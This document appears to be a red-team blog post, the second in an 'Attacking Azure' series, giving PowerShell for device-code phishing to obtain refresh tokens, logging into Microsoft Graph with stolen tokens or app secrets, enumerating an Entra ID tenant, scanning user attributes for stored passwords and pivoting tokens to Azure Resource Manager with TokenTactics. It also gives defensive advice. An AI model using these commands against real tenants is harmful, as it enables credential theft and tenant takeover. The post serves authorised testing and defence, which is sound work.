@@ -1,0 +1,278 @@
+---
+title: "Attacking Azure part 2: initial access and Graph enumeration"
+description: "Three ways to open a Microsoft Graph session with a stolen credential, a full enumeration pass across users, groups, devices, apps, roles, PIM, and OAuth consent grants, and pivoting a Graph token to Azure Resource Manager with TokenTactics."
+date: 2026-12-02
+seriesSlug: "azure-offensive"
+seriesTitle: "Attacking Azure"
+seriesPart: 2
+seriesDescription: "Offensive Azure and Entra ID: unauthenticated recon through Graph enumeration, token pivoting, RBAC abuse, and tenant-boundary attacks."
+tags: ["azure", "entra-id", "microsoft-graph", "red-team", "azure-offensive"]
+draft: false
+---
+
+> Lab notes from authorised assessments and training environments. Do not point these techniques at tenants you do not own or have written permission to test.
+
+Part 1 covered everything you can learn before you have a credential. This part assumes you now have one, a phished password, a device code a user approved, a leaked app secret, and walks through turning that into a Microsoft Graph session, then enumerating the tenant through it end to end.
+
+This is **part 2** of the Attacking Azure series. [Part 1](/blog/azure-unauthenticated-recon/) covers unauthenticated recon. Later parts cover [the attack chain](/blog/azure-attack-chain/) and [persistence and tenant-boundary abuse](/blog/azure-persistence-and-pivot/).
+
+## Three ways into Microsoft Graph
+
+A user credential goes through device code. The module can do this in one line if you don't need the raw tokens:
+
+```powershell
+Connect-MgGraph -Scopes "User.Read.All" -UseDeviceAuthentication
+```
+
+The manual version is slower but hands you the refresh token directly, which matters later for the ARM pivot:
+
+```powershell
+$body = @{ client_id = "<first-party-client-id>"; scope = ".default openid email offline_access" }
+$auth = Invoke-RestMethod -Method Post -Uri "https://login.microsoftonline.com/common/oauth2/v2.0/devicecode" -Body $body
+$auth.message   # tells the user to enter the code at microsoft.com/devicelogin
+
+$body = @{ client_id = "<first-party-client-id>"; grant_type = "urn:ietf:params:oauth:grant-type:device_code"; code = $auth.device_code }
+$tokens = Invoke-RestMethod -Method Post -Uri "https://login.microsoftonline.com/common/oauth2/v2.0/token" -Body $body -ErrorAction SilentlyContinue
+
+Connect-MgGraph -AccessToken ($tokens.access_token | ConvertTo-SecureString -AsPlainText -Force)
+```
+
+Any public, first-party Microsoft client ID works here. Several don't need admin consent, which is exactly what makes this a usable phishing flow and not just a developer convenience.
+
+An app registration's credential goes through app-only auth, by certificate, client secret, or managed identity:
+
+```powershell
+Connect-MgGraph -ClientId "<app-id>" -TenantId "<tenant-id>" -CertificateThumbprint "<thumbprint>"
+Connect-MgGraph -TenantId "<tenant-id>" -ClientSecretCredential $cred
+Connect-MgGraph -Identity
+```
+
+A bare access token from anywhere else, a password spray hit, a stolen refresh token, plugs straight in:
+
+```powershell
+Connect-MgGraph -AccessToken $accessToken
+Get-MgContext
+Get-MgOrganization | fl *
+```
+
+## Enumerate through Graph
+
+Start broad, then narrow by object type. Every example below takes `-All` or a filter, run it unfiltered first on a small tenant, filtered on a large one.
+
+**Tenant and domain info**
+
+```powershell
+Get-MgOrganization | fl *
+Get-MgDomain | ft Id,IsVerified,IsDefault,AuthenticationType
+Get-MgDomain | ?{ $_.AuthenticationType -eq 'Federated' }   # ADFS or other federation, a different attack surface entirely
+```
+
+A federated domain means authentication for that domain doesn't happen in Entra ID at all. Flag it and move on, that's a separate target.
+
+**Users**
+
+```powershell
+Get-MgUser -All
+Get-MgUser -Filter "startsWith(DisplayName, 'a')" -ConsistencyLevel eventual
+Get-MgUser -Search '"DisplayName:admin"' -ConsistencyLevel eventual
+Get-MgUser -All | ?{ $_.OnPremisesSecurityIdentifier -ne $null }   # synced from on-prem AD, flip -ne to -eq for cloud-only
+Get-MgUserCreatedObject -UserId <user> | fl *
+Get-MgUserOwnedObject -UserId <user> | fl *
+```
+
+Custom attributes sometimes hold what they shouldn't. Worth a dedicated pass across every property on every user:
+
+```powershell
+Get-MgUser -All | %{ $p = $_; $p.PSObject.Properties.Name | %{ if ($p.$_ -match 'password') { "$($p.UserPrincipalName) - $_ - $($p.$_)" } } }
+```
+
+**Authentication methods**
+
+What a user has registered tells you what's phishable and what isn't:
+
+```powershell
+Get-MgUserAuthenticationMethod -UserId <user>
+Get-MgUserAuthenticationPhoneMethod -UserId <user>
+Get-MgUserAuthenticationEmailMethod -UserId <user>
+Get-MgUserAuthenticationFido2Method -UserId <user>
+Get-MgUserAuthenticationMicrosoftAuthenticatorMethod -UserId <user>
+```
+
+FIDO2 and Authenticator with number matching resist AiTM phishing. SMS and voice calls on the phone method don't. A user with only a phone method registered is your best phishing target in the tenant.
+
+Licensing tells you which premium features are even active:
+
+```powershell
+Get-MgUserLicenseDetail -UserId <user>
+```
+
+No Entra ID P2 license anywhere means no PIM and no Identity Protection risk scoring, regardless of what you'd otherwise expect from a tenant this size.
+
+**Groups and roles**
+
+```powershell
+Get-MgGroup -All
+Get-MgGroup | ?{ $_.GroupTypes -eq 'DynamicMembership' }
+Get-MgGroup -All | ?{ $_.OnPremisesSecurityIdentifier -ne $null }   # flip -ne to -eq for Entra-native groups
+Get-MgGroupMember -GroupId <group-id>
+Get-MgGroupOwner -GroupId <group-id>
+(Get-MgUserMemberOf -UserId <user>).AdditionalProperties
+(Get-MgUserTransitiveMemberOf -UserId <user>).AdditionalProperties
+```
+
+A group owner can add members, including themselves, without being one. Owning a group that's nested into a privileged group is the same privilege as being in that group directly, and direct `MemberOf` won't show it, `TransitiveMemberOf` will.
+
+```powershell
+Get-MgDirectoryRoleTemplate        # every role that could be enabled
+Get-MgDirectoryRole                 # roles actually enabled in this tenant
+$roleId = (Get-MgDirectoryRole -Filter "DisplayName eq 'Global Administrator'").Id
+(Get-MgDirectoryRoleMember -DirectoryRoleId $roleId).AdditionalProperties
+```
+
+**Privileged Identity Management**
+
+`Get-MgDirectoryRoleMember` only shows standing assignments. PIM-eligible roles don't show up until someone activates them:
+
+```powershell
+Get-MgRoleManagementDirectoryRoleEligibilitySchedule -All
+Get-MgRoleManagementDirectoryRoleEligibilitySchedule -Filter "principalId eq '<user-id>'"
+Get-MgRoleManagementDirectoryRoleAssignmentScheduleInstance -All   # who has a role active right now, time-bound
+```
+
+A user eligible for Global Administrator is one self-service activation away from it, often with no approval step. Worth knowing before you write a user off as low-value.
+
+**Devices**
+
+```powershell
+Get-MgDevice -All | fl *
+Get-MgDevice -All | ?{ $_.ApproximateLastSignInDateTime -ne $null }   # drop stale devices
+Get-MgDevice -All | ?{ $_.IsCompliant -eq "True" }                    # Intune-managed
+(Get-MgUserOwnedDevice -UserId <user>).AdditionalProperties
+(Get-MgUserRegisteredDevice -UserId <user>).AdditionalProperties
+```
+
+`Get-MgDeviceRegisteredOwner` and `Get-MgDeviceRegisteredUser` give the reverse direction. Loop both over every ID from `Get-MgDevice -All` when you want the full device-to-user map instead of one device at a time:
+
+```powershell
+$ids = (Get-MgDevice -All).Id
+foreach ($i in $ids) { (Get-MgDeviceRegisteredOwner -DeviceId $i).AdditionalProperties.userPrincipalName }
+```
+
+**Applications and service principals, where the credentials live**
+
+```powershell
+Get-MgApplication -All
+Get-MgApplication -All | ?{ $_.PasswordCredentials -ne $null }
+Get-MgServicePrincipal -All | ?{ $_.KeyCredentials -ne $null }
+(Get-MgApplicationOwner -ApplicationId <app-id>).AdditionalProperties.userPrincipalName
+(Get-MgServicePrincipalOwner -ServicePrincipalId <sp-id>).AdditionalProperties.userPrincipalName
+Get-MgServicePrincipalOwnedObject -ServicePrincipalId <sp-id>
+Get-MgServicePrincipalCreatedObject -ServicePrincipalId <sp-id>
+Get-MgServicePrincipalMemberOf -ServicePrincipalId <sp-id> | fl *
+```
+
+An app's `.Web`, `.Spa`, and `.PublicClient` properties can show it was created from a built-in Entra ID application template rather than by hand. A sync or provisioning app, for example, carries a `HomePageUrl` under `account.activedirectory.windowsazure.com` and a matching `ApplicationTemplateId`:
+
+```powershell
+$app = Get-MgApplicationByAppId -AppId <app-id>
+$app.Web; $app.Spa; $app.PublicClient
+Get-MgApplicationTemplate -ApplicationTemplateId <template-id> | fl *
+Get-MgServicePrincipal -Filter "appId eq '<app-id>'" | fl DisplayName,Id,ServicePrincipalType,Tags
+```
+
+The template name tells you what the app is for, directory sync, provisioning, SSO, and the service principal check confirms whether the enterprise application side was actually set up or just registered.
+
+**Who has a role on which app**
+
+```powershell
+Get-MgUserAppRoleAssignment -UserId <user> | fl *
+Get-MgGroupAppRoleAssignment -GroupId <group-id> | fl *
+```
+
+**OAuth consent grants**
+
+Delegated permissions a user or admin already consented to, often forgotten, never reviewed:
+
+```powershell
+Get-MgOauth2PermissionGrant -All
+Get-MgOauth2PermissionGrant -All | ?{ $_.Scope -match 'Mail.Read|Files.Read|Directory' }
+Get-MgServicePrincipalOauth2PermissionGrant -ServicePrincipalId <sp-id>
+```
+
+A grant with `ConsentType: AllPrincipals` means an admin consented on behalf of the whole tenant, for any user to use. If that app's credential is exposed, every one of those scopes is exposed with it.
+
+**Finding the commands themselves**
+
+```powershell
+Find-MgGraphCommand -Command *User*
+Find-MgGraphCommand -Uri .*users -Method Get
+Find-MgGraphCommand -Command Get-MgUser | select -First 1 -ExpandProperty Permissions
+Find-MgGraphPermission application
+Get-Command -Module Microsoft.Graph* -Verb Get -Noun *user*
+```
+
+The permissions lookup matters more than it looks. It tells you exactly what a cmdlet needs, which tells you exactly what your current token can and can't do before you waste a call finding out the hard way.
+
+## Find application secrets and certificates
+
+`Get-MgApplication` returns `KeyCredentials` and `PasswordCredentials` for every app. The values aren't shown, but their presence is:
+
+```powershell
+Get-MgApplication -Property DisplayName,AppId,Id,KeyCredentials,PasswordCredentials | fl *
+```
+
+The same query over the raw Graph API is faster to filter and script against for a full tenant dump:
+
+```powershell
+$apps = (Invoke-MgGraphRequest -Method GET -Uri "https://graph.microsoft.com/v1.0/applications").value
+$apps | select displayName, appId, keyCredentials, passwordCredentials | Export-Clixml -Path .\apps.xml
+```
+
+An app with a certificate and broad Graph or ARM permissions is the next pivot point, not this one. Save the output and move on.
+
+## Pivot the Graph token to Azure Resource Manager
+
+A Graph token's audience is `graph.microsoft.com`. It does nothing against `management.azure.com`. Azure's own control plane runs on a separate token audience, so enumerating Entra ID tells you nothing about what the same identity can reach in Azure until you get a second token scoped for it.
+
+[TokenTactics](https://github.com/rvrsh3ll/TokenTactics) does the exchange from the refresh token you already have:
+
+```powershell
+Import-Module .\TokenTactics.psd1
+$armToken = (Invoke-RefreshToAzureManagementToken -domain contoso.onmicrosoft.com -refreshToken $tokens.refresh_token).access_token
+Connect-AzAccount -AccessToken $armToken -AccountId user@contoso.onmicrosoft.com
+Get-AzResource
+Get-AzRoleAssignment
+```
+
+[TokenTacticsV2](https://github.com/f-bader/TokenTacticsV2) is the actively maintained fork. It adds the v2.0 token endpoint and continuous access evaluation support the original doesn't handle.
+
+## What each finding tells you next
+
+| Finding | Next step |
+|---------|-----------|
+| User synced from on-prem AD | On-prem compromise reaches this tenant too |
+| Federated domain (`AuthenticationType: Federated`) | Authentication happens outside Entra ID, a different target entirely |
+| Password-like string in a custom attribute | Try it, this happens more than it should |
+| User with only a phone authentication method | Best phishing target in the tenant, SMS and voice aren't AiTM-resistant |
+| Group ownership on a group nested into a privileged group | Same privilege as direct membership, `MemberOf` alone won't show it |
+| User eligible for a privileged role via PIM | One self-service activation away, often with no approval |
+| App with `PasswordCredentials` or `KeyCredentials` set | A credential exists even though the value isn't shown, find where it's used |
+| App built from a sync/provisioning template | Likely holds directory-wide write permissions by design |
+| OAuth grant with `ConsentType: AllPrincipals` | Tenant-wide delegated access, a leaked app credential now reaches every scope granted |
+| Device marked `IsCompliant` with an owner you control | Conditional Access policies that trust compliant devices now trust you |
+| Service principal with broad Graph permissions | Potential path to directory-wide read or write |
+| `Get-AzRoleAssignment` returns anything | The identity reaches Azure resources, not just Entra ID, continue into the attack chain |
+| No ARM role assignments at all | This identity is Entra-only, stay in Graph for further escalation |
+
+## Defensive notes
+
+- Alert on `/devicecode` and `/token` requests with grant type `device_code` outside your expected client IDs. Most tenants never use device code flow legitimately.
+- Rotate app secrets and certificates on a schedule. A `PasswordCredentials` entry with no expiry or a multi-year lifetime is a standing risk, not a one-time finding.
+- Audit service principal owners and their Graph permissions separately from user permissions. Over-permissioned apps are a more common path to Global Admin than over-permissioned users.
+- Review what Intune compliance actually grants. A compliant-device Conditional Access rule is only as strong as how hard it is to mark a device compliant.
+- Review PIM-eligible role assignments with the same scrutiny as standing membership. Eligible is not the same as safe.
+- Audit OAuth2 permission grants on a schedule, especially anything with `AllPrincipals` consent, and revoke what nobody remembers approving.
+- Move users off SMS and voice call authentication methods. Neither resists a real-time phishing proxy.
+- A Graph-only compromise is not a contained incident. Assume the same refresh token reaches Azure Resource Manager until you've checked.
+
+Next in the series: [following the privilege escalation chain through Key Vault and Azure RBAC](/blog/azure-attack-chain/).
